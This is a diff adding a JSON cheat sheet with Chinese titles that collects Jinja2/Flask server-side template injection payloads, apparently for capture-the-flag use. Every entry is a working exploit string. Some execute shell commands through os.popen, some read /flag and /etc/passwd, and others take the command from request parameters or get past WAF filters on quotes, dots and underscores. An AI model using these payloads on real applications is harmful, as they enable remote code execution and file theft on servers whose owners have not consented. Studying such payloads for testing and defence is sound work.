@@ -1,0 +1,46 @@
+[
+  {
+    "title": "魔术方法备忘（节选）",
+    "text": "__class__ / __mro__ / __bases__ / __subclasses__() / __init__ / __globals__ / __builtins__ / __getitem__"
+  },
+  {
+    "title": "获取 object 基类",
+    "text": "{{ ''.__class__.__mro__[1] }}"
+  },
+  {
+    "title": "子类列表（输出可能极长）",
+    "text": "{{ ''.__class__.__mro__[1].__subclasses__() }}"
+  },
+  {
+    "title": "上下文无关：lipsum → os.popen",
+    "text": "{{ lipsum.__globals__.os.popen('id').read() }}"
+  },
+  {
+    "title": "上下文无关：url_for → open 读文件",
+    "text": "{{ url_for.__globals__.__builtins__.open('/flag','r').read() }}"
+  },
+  {
+    "title": "外部传参：GET",
+    "text": "{{ lipsum.__globals__.os.popen(request.args.cmd).read() }}&cmd=id"
+  },
+  {
+    "title": "绕过引号：request.args 分片",
+    "text": "{{ lipsum.__globals__[request.args.a][request.args.b](request.args.input).read() }}&a=os&b=popen&input=cat /flag"
+  },
+  {
+    "title": "WAF 无点号：用 |attr",
+    "text": "{{ lipsum|attr(request.values.x)|attr(request.values.y)() }}"
+  },
+  {
+    "title": "WAF 无下划线：|select|string 取字符",
+    "text": "{{ (lipsum|select|string|list).pop(24) }}"
+  },
+  {
+    "title": "format 构造属性名字符串",
+    "text": "{{ \"\".__getattribute__(\"{0:c}{1:c}\".format(95,95)) }}"
+  },
+  {
+    "title": "查找 FileLoader 并读文件（索引因环境而异）",
+    "text": "{% set a = ''.__class__.__mro__[1].__subclasses__() %}{{ a[?].get_data(0,'/etc/passwd') }}"
+  }
+]
